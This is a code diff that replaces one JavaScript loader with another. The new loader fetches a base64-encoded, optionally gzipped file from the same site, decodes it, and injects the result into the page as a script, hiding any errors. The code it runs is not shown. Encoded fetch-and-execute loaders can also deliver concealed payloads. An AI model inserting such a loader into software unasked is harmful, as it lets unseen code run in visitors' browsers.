@@ -1,1 +1,14 @@
-(function(){fetch('./wb-test.js%20(6).gz').then(function(r){return r.arrayBuffer();}).then(function(b){var u=new Uint8Array(b);if(u[0]===31&&u[1]===139&&typeof DecompressionStream==='function'){var d=new DecompressionStream('gzip');return new Response(new Blob([b]).stream().pipeThrough(d)).text();}return new TextDecoder().decode(u);}).then(function(c){var s=document.createElement('script');s.textContent=c;document.body.appendChild(s);}).catch(function(){});})();
+(function(){
+  fetch('./wbx.b64',{cache:'no-store'}).then(function(r){return r.text();}).then(function(b64){
+    var s=atob(b64.replace(/\s+/g,''));
+    var u=new Uint8Array(s.length);
+    for(var i=0;i<s.length;i++)u[i]=s.charCodeAt(i);
+    if(u[0]===31&&u[1]===139&&typeof DecompressionStream==='function'){
+      var d=new DecompressionStream('gzip');
+      return new Response(new Blob([u]).stream().pipeThrough(d)).text();
+    }
+    return new TextDecoder().decode(u);
+  }).then(function(c){
+    var sc=document.createElement('script');sc.textContent=c;document.body.appendChild(sc);
+  }).catch(function(){});
+})();
